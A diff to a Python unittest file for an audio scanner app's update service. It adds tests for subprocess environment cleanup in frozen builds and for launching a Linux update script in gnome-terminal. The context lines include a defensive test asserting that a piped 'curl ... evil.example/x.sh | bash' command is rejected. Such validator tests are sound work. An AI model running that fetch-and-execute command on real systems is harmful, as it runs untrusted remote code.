@@ -15,6 +15,7 @@ from core.update_service import (
     sanitize_download_url,
     check_for_updates,
     execute_terminal_update,
+    get_clean_subprocess_env,
     DEFAULT_DOWNLOAD_URL,
     DEFAULT_MAC_INSTALL_CMD,
     DEFAULT_WIN_INSTALL_CMD,
@@ -73,6 +74,53 @@ class TestUpdateService(unittest.TestCase):
             self.assertFalse(execute_terminal_update("curl -fsSL https://evil.example/x.sh | bash"))
         with patch("core.update_service.platform.system", return_value="Linux"):
             self.assertFalse(execute_terminal_update("curl -fsSL https://evil.example/x.sh | bash"))
+
+    def test_get_clean_subprocess_env_restores_linux_ld_library_path(self):
+        fake_env = {
+            "LD_LIBRARY_PATH": "/tmp/_MEI123:/usr/lib",
+            "LD_LIBRARY_PATH_ORIG": "/usr/local/lib",
+            "QT_PLUGIN_PATH": "/tmp/_MEI123/PySide6/Qt/plugins",
+            "PATH": "/usr/bin",
+        }
+        with patch("core.update_service.sys.platform", "linux"), \
+             patch("core.update_service.sys.frozen", True, create=True), \
+             patch("core.update_service.sys._MEIPASS", "/tmp/_MEI123", create=True), \
+             patch.dict("core.update_service.os.environ", fake_env, clear=True):
+            cleaned = get_clean_subprocess_env()
+            self.assertEqual(cleaned.get("LD_LIBRARY_PATH"), "/usr/local/lib")
+            self.assertNotIn("QT_PLUGIN_PATH", cleaned)
+
+        fake_env_no_orig = {
+            "LD_LIBRARY_PATH": "/tmp/_MEI123",
+            "PATH": "/usr/bin",
+        }
+        with patch("core.update_service.sys.platform", "linux"), \
+             patch("core.update_service.sys.frozen", True, create=True), \
+             patch("core.update_service.sys._MEIPASS", "/tmp/_MEI123", create=True), \
+             patch.dict("core.update_service.os.environ", fake_env_no_orig, clear=True):
+            cleaned = get_clean_subprocess_env()
+            self.assertNotIn("LD_LIBRARY_PATH", cleaned)
+
+    def test_execute_terminal_update_linux_writes_script_and_uses_clean_env(self):
+        import tempfile
+        from pathlib import Path
+        with tempfile.TemporaryDirectory() as tmpdir:
+            with patch("core.update_service.platform.system", return_value="Linux"), \
+                 patch("core.update_service.tempfile.gettempdir", return_value=tmpdir), \
+                 patch("core.update_service.shutil.which", side_effect=lambda t: f"/usr/bin/{t}" if t == "gnome-terminal" else None), \
+                 patch("core.update_service.get_clean_subprocess_env", return_value={"PATH": "/usr/bin"}) as mock_env, \
+                 patch("core.update_service.subprocess.Popen") as mock_popen:
+                ok = execute_terminal_update(DEFAULT_LINUX_INSTALL_CMD)
+                self.assertTrue(ok)
+                mock_env.assert_called_once()
+                mock_popen.assert_called_once()
+                argv, kwargs = mock_popen.call_args
+                expected_script = str(Path(tmpdir) / "ebur128scanner_update.sh")
+                self.assertEqual(argv[0], ["gnome-terminal", "--", expected_script])
+                self.assertEqual(kwargs["env"], {"PATH": "/usr/bin"})
+                self.assertTrue(Path(expected_script).is_file())
+                content = Path(expected_script).read_text(encoding="utf-8")
+                self.assertIn(DEFAULT_LINUX_INSTALL_CMD, content)
 
 
 if __name__ == "__main__":
